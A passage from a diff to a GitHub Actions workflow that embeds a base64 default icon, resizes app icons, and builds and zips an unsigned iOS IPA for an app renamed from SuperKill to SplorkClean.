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"""
+          pathlib.Path("/tmp/sk_default_icon.jpg").write_bytes(base64.b64decode("".join(data.split())))
+          SK_ICON_B64
+          SRC=/tmp/sk_default_icon.jpg
+          echo "--- workspace icon.png ---"
+          ls -l icon.png 2>/dev/null || echo "workspace 里没有 icon.png"
+          ICON_MIN=20000
+          if [ -f icon.png ] && [ "$(stat -f%z icon.png)" -gt "$ICON_MIN" ]; then
+            SRC=icon.png
+            echo "[*] 使用仓库根目录的 icon.png"
+          else
+            echo "[*] 本地没找到可用的 icon.png，改为从 raw.githubusercontent 拉取"
+            curl -fsSL "https://raw.githubusercontent.com/${GITHUB_REPOSITORY}/${GITHUB_REF_NAME}/icon.png" -o icon.png || true
+            if [ -f icon.png ] && [ "$(stat -f%z icon.png)" -gt "$ICON_MIN" ]; then
+              SRC=icon.png
+              echo "[*] 下载成功，使用远端 icon.png"
+            fi
+          fi
+          sips -s format png -z 180 180 "$SRC" --out Resources/AppIcon60x60@3x.png >/dev/null
+          sips -s format png -z 120 120 "$SRC" --out Resources/AppIcon60x60@2x.png >/dev/null
+          sips -s format png -z 76 76 "$SRC" --out Resources/AppIcon76x76.png >/dev/null
+          sips -s format png -z 152 152 "$SRC" --out Resources/AppIcon76x76@2x.png >/dev/null
+          echo "--- icon source ---"; ls -l "$SRC"
+          echo "--- generated icons ---"; ls -l Resources/AppIcon*.png
+          ICON_BYTES=$(stat -f%z Resources/AppIcon60x60@3x.png)
+          echo "180px icon = ${ICON_BYTES} bytes"
 
       - name: 安装 XcodeGen
         run: brew install xcodegen
 
       - name: 编译并打包（未签名）
-        run: bash scripts/build_ipa.sh
-
-      - name: 列出产物
-        run: ls -lh build/out
+        run: |
+          set -euo pipefail
+          xcodegen generate --spec project.yml
+          xcodebuild -project SplorkClean.xcodeproj \
+            -target SplorkClean \
+            -configuration Release \
+            -sdk iphoneos \
+            CONFIGURATION_BUILD_DIR="$PWD/build/app" \
+            PRODUCT_BUNDLE_IDENTIFIER="$BUNDLE_ID" \
+            SK_APP_GROUP="$APP_GROUP" \
+            CODE_SIGNING_ALLOWED=NO \
+            CODE_SIGNING_REQUIRED=NO \
+            CODE_SIGN_IDENTITY="" \
+            build
+          mkdir -p build/out/Payload
+          cp -R build/app/SplorkClean.app build/out/Payload/
+          cp Resources/AppIcon60x60@2x.png Resources/AppIcon60x60@3x.png Resources/AppIcon76x76.png Resources/AppIcon76x76@2x.png build/out/Payload/SplorkClean.app/
+          /usr/libexec/PlistBuddy -c "Set :SKAppGroup $APP_GROUP" build/out/Payload/SplorkClean.app/Info.plist || true
+          /usr/libexec/PlistBuddy -c "Set :CFBundleDisplayName $APP_NAME" build/out/Payload/SplorkClean.app/Info.plist || true
+          echo "--- bundle contents ---"; ls -l build/out/Payload/SplorkClean.app
+          du -sh build/out/Payload/SplorkClean.app
+          test -f build/out/Payload/SplorkClean.app/AppIcon60x60@3x.png || { echo 'ICON MISSING'; exit 1; }
+          (cd build/out && zip -qry SplorkClean-unsigned.ipa Payload)
+          ls -lh build/out/SplorkClean-unsigned.ipa
 
       - name: 上传 artifact
         uses: actions/upload-artifact@v4
         with:
-          name: SuperKill-unsigned-ipa
+          name: SplorkClean-unsigned-ipa
           path: build/out/*.ipa
           if-no-files-found: error
